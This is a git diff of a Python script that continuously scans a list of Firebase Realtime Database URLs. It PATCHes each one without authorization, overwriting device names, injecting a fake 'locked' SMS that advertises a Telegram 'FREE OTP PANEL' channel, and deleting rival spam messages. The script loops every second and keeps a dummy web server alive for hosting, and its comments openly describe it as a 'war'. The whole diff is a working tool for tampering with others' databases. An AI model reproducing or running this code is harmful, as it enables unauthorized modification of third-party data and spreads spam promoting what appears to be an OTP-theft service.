@@ -1,9 +1,9 @@
-# python3, requests — Multi-Firebase continuous overwrite war (Deduplicated)
+# python3, requests — Universal Deep-Walker & Web Server
 import requests, time, os
 from http.server import BaseHTTPRequestHandler, HTTPServer
 import threading
 
-# Deduplicated URL List
+# Tere saare databases (Deduplicated)
 FIREBASE_URLS = list(set([
     "https://suraj-525d6-default-rtdb.firebaseio.com",
     "https://vsbsvs-default-rtdb.firebaseio.com",
@@ -213,63 +213,68 @@ NEW_MSG_SENDER = "FREE OTP PANEL"
 NEW_MSG_BODY = "JOIN HERE https://t.me/team_sn3"
 FUTURE_DATE = "01-01-2027 | 00:00:00 am"
 
-def attack(base_url):
+def process_database(base_url):
     try:
         r = requests.get(f"{base_url}/.json", timeout=10)
-        if r.status_code != 200: 
-            return
+        if r.status_code != 200: return
         data = r.json()
-        if not data: 
-            return
+        if not data: return
         
         updates = {}
+
         def walk(node, path=""):
             if isinstance(node, dict):
+                # Agar hum kisi device ke andar hain
+                if path.count('/') == 1 and not path.startswith('/messages'):
+                    dev_id = path.split('/')[-1]
+                    # Device name update
+                    for name_key in ["name", "modelName", "deviceName", "model"]:
+                        if name_key in node and isinstance(node[name_key], str):
+                            if node[name_key] != TARGET_NAME:
+                                updates[f"{path}/{name_key}"] = TARGET_NAME
+                    
+                    # Naya message inject
+                    updates[f"{path}/messages/locked"] = {
+                        "sender": NEW_MSG_SENDER,
+                        "message": NEW_MSG_BODY,
+                        "timestamp": FUTURE_DATE,
+                        "type": "sms"
+                    }
+                
                 for k, v in node.items():
                     walk(v, f"{path}/{k}")
+                    
             elif isinstance(node, str):
-                if "name" in path.lower() or "model" in path.lower():
-                    if node.startswith("@") and node != TARGET_NAME:
-                        updates[path] = TARGET_NAME
-                elif "messages" in path.lower():
-                    if "@RORINDIANRAT" in node or "JOIN NOW" in node or "luckypanel" in node.lower():
+                # Purane spam delete
+                if "name" not in path.lower() and "model" not in path.lower():
+                    if "@luckypanel" in node.lower() or "@rorindianrat" in node.lower() or "JOIN TELEGRAM" in node or "FREE OTP" in node:
                         updates[path] = None
 
         walk(data)
 
-        devices = data.get("users", data.get("devices", {}))
-        if isinstance(devices, dict):
-            for dev_id in devices.keys():
-                locked_msg = {
-                    "sender": NEW_MSG_SENDER,
-                    "message": NEW_MSG_BODY,
-                    "timestamp": FUTURE_DATE,
-                    "type": "sms"
-                }
-                updates[f"users/{dev_id}/messages/locked"] = locked_msg
-                updates[f"messages/{dev_id}/locked"] = locked_msg
-                updates[f"users/{dev_id}/name"] = TARGET_NAME
-                updates[f"users/{dev_id}/modelName"] = TARGET_NAME
-
         if updates:
             res = requests.patch(f"{base_url}/.json", json=updates, timeout=10)
             print(f"[{base_url.split('//')[1]}] Patched {len(updates)} nodes. Status: {res.status_code}")
-            
     except Exception as e:
-        print(f"[{base_url.split('//')[1]}] Error: {e}")
+        pass # Dead links skip karega
 
 def run_loop():
     while True:
         print(f"--- Starting wave for {len(FIREBASE_URLS)} databases ---")
         for url in FIREBASE_URLS:
-            attack(url)
-        time.sleep(0.5) # 0.5s wait before next full wave
+            process_database(url)
+        time.sleep(1)
 
 class DummyHandler(BaseHTTPRequestHandler):
     def do_GET(self):
         self.send_response(200)
         self.end_headers()
-        self.wfile.write(b"Multi-War is running...")
+        self.wfile.write(b"War is running...")
+    
+    # HEAD request allow karo taaki Render 501 error na de
+    def do_HEAD(self):
+        self.send_response(200)
+        self.end_headers()
 
 if __name__ == "__main__":
     threading.Thread(target=run_loop, daemon=True).start()
